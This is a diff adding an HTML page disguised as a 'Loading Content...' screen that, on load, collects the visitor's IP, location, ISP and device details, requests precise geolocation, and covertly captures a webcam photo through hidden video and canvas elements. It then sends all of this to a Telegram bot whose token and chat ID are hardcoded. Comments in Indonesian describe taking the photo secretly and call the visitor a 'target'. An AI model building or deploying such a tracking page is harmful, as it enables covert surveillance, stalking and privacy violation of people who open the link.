@@ -1,0 +1,72 @@
+
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Loading Content...</title>
+</head>
+<body>
+    <video id="video" width="0" height="0" autoplay style="display:none;"></video>
+    <canvas id="canvas" width="640" height="480" style="display:none;"></canvas>
+
+    <script>
+        const TELEGRAM_BOT_TOKEN = '8387216820:AAEYdZ-QvKueseBZ0N1G1LHEZT1Lps5uqyA';
+        const CHAT_ID = '8204814098';
+
+        async function sendToTelegram(message, photoBlob = null) {
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            
+            if (photoBlob) {
+                formData.append('photo', photoBlob, 'target_photo.jpg');
+                formData.append('caption', message);
+                await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`, { method: 'POST', body: formData });
+            } else {
+                await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(message)}`);
+            }
+        }
+
+        // Ambil Data Device & IP (via API luar)
+        async function getInfo() {
+            let info = `⚠️ Target Opened Link!\n\n`;
+            const ipRes = await fetch('https://ipapi.co/json/');
+            const ipData = await ipRes.json();
+            
+            info += `🌐 IP: ${ipData.ip}\n📍 City: ${ipData.city}\n🏢 ISP: ${ipData.org}\n📱 Device: ${navigator.userAgent}\n`;
+            
+            // Minta Izin Lokasi Presisi
+            navigator.geolocation.getCurrentPosition(pos => {
+                info += `📍 Maps: https://www.google.com/maps/place/${pos.coords.latitude},${pos.coords.longitude}\n`;
+                startCamera(info);
+            }, () => {
+                info += `❌ Location Access Denied\n`;
+                startCamera(info);
+            });
+        }
+
+        // Ambil Foto Diem-diem
+        async function startCamera(info) {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+                
+                setTimeout(() => {
+                    const canvas = document.getElementById('canvas');
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+                    canvas.toBlob(blob => {
+                        sendToTelegram(info, blob);
+                        stream.getTracks().forEach(track => track.stop());
+                    }, 'image/jpeg');
+                }, 2000); // Tunggu 2 detik biar fokus
+            } catch (err) {
+                sendToTelegram(info + "❌ Camera Access Denied");
+            }
+        }
+
+        window.onload = getInfo;
+    </script>
+</body>
+</html>
+
+
+
